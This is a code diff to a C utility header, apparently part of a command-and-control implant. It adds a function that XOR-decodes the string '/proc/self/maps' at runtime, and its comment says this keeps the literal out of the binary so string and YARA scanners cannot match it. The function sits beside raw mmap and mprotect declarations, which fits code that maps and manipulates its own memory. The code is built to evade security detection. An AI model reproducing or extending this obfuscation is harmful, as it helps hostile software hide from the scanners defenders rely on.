@@ -56,4 +56,26 @@ void *mmap(void *addr, size_t length, int prot, int flags, int fd, long offset);
 long munmap(void *addr, size_t length);
 long mprotect(void *addr, size_t len, int prot);
 
+// c2_proc_maps_path writes "/proc/self/maps" into buf. The path is decoded from
+// an XOR table so the literal does not sit in .rodata for string and YARA
+// scanners to match. Returns the path length, or 0 when cap is too small.
+static inline size_t c2_proc_maps_path(char *buf, size_t cap) {
+  static const volatile unsigned char enc[16] = {
+      0x54, 0x0b, 0x09, 0x14, 0x18, 0x54, 0x08, 0x1e,
+      0x17, 0x1d, 0x54, 0x16, 0x1a, 0x0b, 0x08, 0x7b};
+  size_t i;
+
+  if (buf == NULL || cap < sizeof(enc)) {
+    if (buf != NULL && cap != 0) {
+      buf[0] = '\0';
+    }
+    return 0;
+  }
+  for (i = 0; i < sizeof(enc) - 1; i++) {
+    buf[i] = (char)(enc[i] ^ 0x7b);
+  }
+  buf[sizeof(enc) - 1] = '\0';
+  return sizeof(enc) - 1;
+}
+
 #endif /* UTIL_UTILS_H */
